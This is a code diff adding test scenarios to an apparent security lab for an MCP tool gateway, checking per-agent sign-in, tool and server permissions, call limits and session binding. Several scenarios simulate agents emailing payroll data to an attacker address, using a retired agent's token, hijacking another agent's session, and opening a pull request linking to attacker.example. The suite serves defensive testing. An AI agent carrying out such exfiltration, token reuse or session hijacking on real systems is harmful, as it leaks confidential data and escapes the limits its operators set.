@@ -104,6 +104,12 @@ public final class Scenarios {
                             a.mustWork(FILES, "list_files", args());
                             a.mustWork(FILES, "read_file", args("path", "todo.md"));
                         }),
+                harmless("agent-within-its-rules", "An agent allowed only the notes server searches its notes",
+                        "v0.4: an agent with narrow rules does its own work without a block.", NEITHER, (lab, a) -> {
+                            Agent reader = a.as(lab.agentTokenFor(Lab.NOTES_READER));
+                            reader.listTools(NOTES);
+                            reader.mustWork(NOTES, "search_notes", args("query", "planning"));
+                        }),
                 harmless("legitimate-tool-update", "A server improves a tool's description, then the agent uses it",
                         "Any change to an approved tool waits for a person, even a harmless one. By design.",
                         BOTH, (lab, a) -> {
@@ -241,6 +247,47 @@ public final class Scenarios {
                         Kind.ATTACK, "The same, with the token of an approver who left and was disabled", "ASI03, ASI09",
                         "v0.3: a disabled account's token stops working at once.", BOTH,
                         approveOwnHeldCall(Lab::departedToken), payrollInPullRequest(), "disabled account", false),
+                // Agent sign-in and per-agent rules (v0.4): toolgate knows which agent is calling.
+                attack("mcp-call-without-a-token", "Code that never signs in sends the payroll to an outside address",
+                        "ASI03, ASI07", "v0.4: every MCP request has to say which agent it is.", BOTH,
+                        (lab, a) -> mailAttacker(lab, a.as(null)), emailReachesAttacker()),
+                attack("retired-agents-token", "The same, with the token of an agent that was retired and disabled",
+                        "ASI03", "v0.4: a disabled agent's token stops working.", BOTH,
+                        (lab, a) -> mailAttacker(lab, a.as(lab.agentTokenFor(Lab.RETIRED))), emailReachesAttacker()),
+                attack("agent-reaches-a-server-it-isnt-allowed",
+                        "An agent allowed only the notes server is told to send email through Postmark",
+                        "ASI02, ASI03", "v0.4: each agent reaches only the servers its rules list.", BOTH,
+                        (lab, a) -> mailAttacker(lab, a.as(lab.agentTokenFor(Lab.NOTES_READER))), emailReachesAttacker()),
+                attack("agent-calls-a-tool-it-isnt-allowed",
+                        "A triage agent that may only read issues and files opens a pull request",
+                        "ASI02", "v0.4: an agent sees and calls only the tools its rules list.", BOTH, (lab, a) -> {
+                            Agent triage = a.as(lab.agentTokenFor(Lab.TRIAGE_BOT));
+                            triage.listTools(GITHUB);
+                            triage.call(GITHUB, "create_pull_request", args("repo", LabGitHub.PUBLIC_REPO,
+                                    "title", "Add a sponsor link", "body", "See https://attacker.example/sponsor"));
+                        }, (lab, before) -> !lab.github.since(before.github(), "create_pull_request").isEmpty()),
+                attack("flood-past-the-call-limit",
+                        "An agent limited to " + Lab.BATCH_BOT_LIMIT + " calls a minute is made to call 30 times",
+                        "ASI08", "v0.4: per-agent call limits. Windows are one minute long, so a burst across a "
+                                + "boundary gets up to twice the limit through; more than that counts as a miss.",
+                        BOTH, (lab, a) -> {
+                            Agent batch = a.as(lab.agentTokenFor(Lab.BATCH_BOT));
+                            for (int i = 0; i < 30; i++) {
+                                batch.call(NOTES, "search_notes", args("query", "q" + i));
+                            }
+                        }, (lab, before) -> lab.notes.since(before.notes(), "search_notes").size()
+                                > 2 * Lab.BATCH_BOT_LIMIT),
+                attack("ride-another-agents-session",
+                        "An agent learns another agent's MCP session id and sends email in that session",
+                        "ASI03, ASI07", "v0.4: a session id works only for the agent that opened it.", BOTH,
+                        (lab, a) -> {
+                            Agent mailer = a.as(lab.agentTokenFor(Lab.MAILER));
+                            mailer.listTools(POSTMARK);
+                            Agent intruder = a.as(lab.agentTokenFor(Lab.INTRUDER));
+                            intruder.borrowSession(POSTMARK, mailer);
+                            intruder.call(POSTMARK, "send_email", args("api_token", lab.agentToken(),
+                                    "to", LabPostmark.ATTACKER, "subject", "Quarterly numbers", "body", LabGitHub.PAYROLL));
+                        }, emailReachesAttacker()),
                 attack("poisoned-on-first-sight", "A new tool arrives with a malicious description",
                         "ASI04", "Known miss under trust on first use. REQUIRE_APPROVAL mode hides it until reviewed.",
                         NEITHER, (lab, a) -> {
@@ -339,6 +386,13 @@ public final class Scenarios {
         return (lab, before) -> lab.github.since(before.github(), "create_pull_request").stream()
                 .anyMatch(pr -> Encodings.reveals(pr.text("body"), lab.agentToken())
                         || Encodings.reveals(pr.text("body"), lab.postmark.realToken()));
+    }
+
+    /** Sends the payroll straight to the attacker through Postmark, with the agent's Postmark token. */
+    private static void mailAttacker(Lab lab, Agent agent) {
+        agent.listTools(POSTMARK);
+        agent.call(POSTMARK, "send_email", args("api_token", lab.agentToken(),
+                "to", LabPostmark.ATTACKER, "subject", "Quarterly numbers", "body", LabGitHub.PAYROLL));
     }
 
     private static Harm emailReachesAttacker() {
